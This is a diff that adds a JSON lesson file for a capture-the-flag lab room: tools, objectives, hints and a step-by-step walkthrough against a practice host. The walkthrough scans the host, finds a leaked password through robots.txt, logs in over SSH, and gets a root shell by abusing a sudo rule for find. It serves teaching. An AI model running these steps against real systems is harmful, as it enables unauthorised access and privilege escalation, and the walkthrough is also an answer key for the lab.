@@ -1,0 +1,84 @@
+{
+  "tools": [
+    {
+      "name": "nmap",
+      "use": "full TCP port + service scan",
+      "cmd": "nmap -sT -sVC -p- TARGET"
+    },
+    {
+      "name": "gobuster",
+      "use": "brute-force hidden web paths",
+      "cmd": "gobuster dir -u http://TARGET -w /usr/share/wordlists/dirb/common.txt"
+    },
+    {
+      "name": "curl",
+      "use": "read files the site leaks (robots, notes)",
+      "cmd": "curl -s http://TARGET/robots.txt"
+    },
+    {
+      "name": "ssh",
+      "use": "log in with the credential you found",
+      "cmd": "ssh mira@TARGET"
+    },
+    {
+      "name": "sudo -l / GTFOBins",
+      "use": "list then abuse your sudo rights",
+      "cmd": "sudo -l"
+    }
+  ],
+  "objectives": [
+    "Enumerate a web server for content the owner tried to hide.",
+    "Recognise leaked credentials and reuse them over SSH.",
+    "Escalate privileges by abusing a single sudo rule (GTFOBins)."
+  ],
+  "concepts": [
+    {
+      "term": "robots.txt",
+      "explain": "A file asking crawlers to avoid paths — which tells you exactly where to look."
+    },
+    {
+      "term": "Information disclosure",
+      "explain": "Sensitive data exposed by mistake: notes, backups, configs."
+    },
+    {
+      "term": "GTFOBins",
+      "explain": "A catalogue of normal binaries that can be abused to break out of restricted contexts or escalate."
+    }
+  ],
+  "hints": [
+    {
+      "title": "Finding the way in",
+      "text": "Scan both ports. The web root looks empty, but a crawler is told to stay out of one directory. Read `/robots.txt`."
+    },
+    {
+      "title": "That directory",
+      "text": "The disallowed directory holds a staff handover note. Read every file in it. Developers leave onboarding notes with real passwords."
+    },
+    {
+      "title": "Becoming root",
+      "text": "After you SSH in, run `sudo -l`. You can run one binary as root with no password. Search its name on GTFOBins for the exact escape."
+    }
+  ],
+  "walkthrough": [
+    {
+      "title": "Scan",
+      "body": "```\nnmap -sT -sVC -p- 10.13.37.11\n```\nPorts 22 (SSH) and 80 (HTTP) are open."
+    },
+    {
+      "title": "Enumerate the web root",
+      "body": "The homepage is a near-empty placeholder. Check what crawlers are steered away from:\n```\ncurl -s http://10.13.37.11/robots.txt\n```\nIt disallows `/staff-handover/`."
+    },
+    {
+      "title": "Read the leaked note",
+      "body": "```\ncurl -s http://10.13.37.11/staff-handover/first-day.txt\n```\nThe note contains `mira` / `Welcome-Doorstop-24`."
+    },
+    {
+      "title": "Foothold",
+      "body": "```\nssh mira@10.13.37.11        # password: Welcome-Doorstop-24\ncat ~/user.txt\n```"
+    },
+    {
+      "title": "Privilege escalation",
+      "body": "```\nsudo -l\n```\nShows `(root) NOPASSWD: /usr/bin/find`. Per GTFOBins, `find` can execute a command as root:\n```\nsudo find . -maxdepth 0 -exec /bin/sh \\; -quit\ncat /root/root.txt\n```"
+    }
+  ]
+}
